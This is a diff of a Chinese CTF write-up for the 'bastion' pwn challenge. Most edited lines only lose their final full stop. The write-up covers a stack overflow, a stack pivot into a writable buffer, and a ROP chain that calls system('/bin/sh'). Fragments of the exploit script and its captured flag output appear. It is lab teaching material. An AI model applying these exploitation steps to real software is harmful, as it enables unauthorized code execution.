@@ -1,6 +1,6 @@
 # bastion 题解
 
-程序只允许 `whoami` 和 `ls`，但拦截白名单不是重点。`copy_to_stack` 把 0x30 字节拷进 0x20 字节的栈缓冲区，返回地址被覆盖；ROP 链放不进这段栈空间，只能挪到别处执行。
+程序只允许 `whoami` 和 `ls`，但拦截白名单不是重点。`copy_to_stack` 把 0x30 字节拷进 0x20 字节的栈缓冲区，返回地址被覆盖；ROP 链放不进这段栈空间，只能挪到别处执行
 
 ```
 $ checksec --file=bastion
@@ -12,7 +12,7 @@ $ checksec --file=bastion
     Stripped:   No
 ```
 
-二进制没 strip，函数名还在；No PIE 也让地址固定。GOT 是只读的，所以后面把链放进可写的 `cmd`，不碰 GOT。
+二进制没 strip，函数名还在；No PIE 也让地址固定。GOT 是只读的，所以后面把链放进可写的 `cmd`，不碰 GOT
 
 启动时显示：
 
@@ -23,7 +23,7 @@ $ checksec --file=bastion
 $
 ```
 
-`whoami` 能执行；直接输入 `cat /flag` 会被拒绝。
+`whoami` 能执行；直接输入 `cat /flag` 会被拒绝
 
 ![checksec](images/01-checksec.png)
 
@@ -111,7 +111,7 @@ pwndbg> p read
 $3 = {<text variable, no debug info>} 0x401070 <read@plt>
 ```
 
-程序里没有 `/bin/sh`（`strings bastion | grep /bin/sh` 没有输出）。链用 `read` 把它写到 `cmd+0x90`；ROP 链到 `cmd+0x88` 结束，这个位置刚好空着。
+程序里没有 `/bin/sh`（`strings bastion | grep /bin/sh` 没有输出），链用 `read` 把它写到 `cmd+0x90`；ROP 链到 `cmd+0x88` 结束，这个位置刚好空着。
 
 ![gadget](images/04-gadget.png)
 
@@ -136,13 +136,13 @@ $3 = {<text variable, no debug info>} 0x401070 <read@plt>
 0x80-0x88  system@plt             system(cmd+0x90)
 ```
 
-`system` 入口时 `rsp` 是 `cmd+0x88`，按 x86-64 ABI 对齐，不用再加一个 `ret`。
+`system` 入口时 `rsp` 是 `cmd+0x88`，按 x86-64 ABI 对齐，不用再加一个 `ret`
 
-迁移后 `rsp` 落在 `cmd` 附近，`system` 还要在它下面使用一段栈空间。`cmd` 前面是 4KB 日志缓冲（`0x404040`–`0x405040`），足够留给 `system`；如果下面只有几十字节的可写区域，调用就会崩。
+迁移后 `rsp` 落在 `cmd` 附近，`system` 还要在它下面使用一段栈空间。`cmd` 前面是 4KB 日志缓冲（`0x404040`–`0x405040`），足够留给 `system`；如果下面只有几十字节的可写区域，调用就会崩
 
-编译时加了 `-Wl,-z,now`，PLT 在启动时就完成绑定，避免第一次调用时的解析过程占用迁移后的栈空间。
+编译时加了 `-Wl,-z,now`，PLT 在启动时就完成绑定，避免第一次调用时的解析过程占用迁移后的栈空间
 
-要分两次发数据：先发 ROP payload；链里的 `read` 到达后，再发 `/bin/sh\x00`。
+要分两次发数据：先发 ROP payload；链里的 `read` 到达后，再发 `/bin/sh\x00`
 
 ```python
 io.send(payload)           # 不带换行
@@ -152,7 +152,7 @@ sleep(0.3)
 io.sendline(b"cat /flag")
 ```
 
-`/bin/sh` 后面的 `\x00` 必须自己加，链里的 `read` 不会帮你补。
+`/bin/sh` 后面的 `\x00` 必须自己加，链里的 `read` 不会帮你补
 
 完整 exp：
 
@@ -200,7 +200,7 @@ bash: 命令不在白名单内
 flag{local_test_flag}
 ```
 
-白名单提示仍会出现，因为输入不是 `whoami` 或 `ls`。打印提示后函数返回，覆盖好的返回地址才让控制流进入栈迁移。
+白名单提示仍会出现，因为输入不是 `whoami` 或 `ls`。打印提示后函数返回，覆盖好的返回地址才让控制流进入栈迁移
 
 ![getshell](images/05-getshell.png)
 
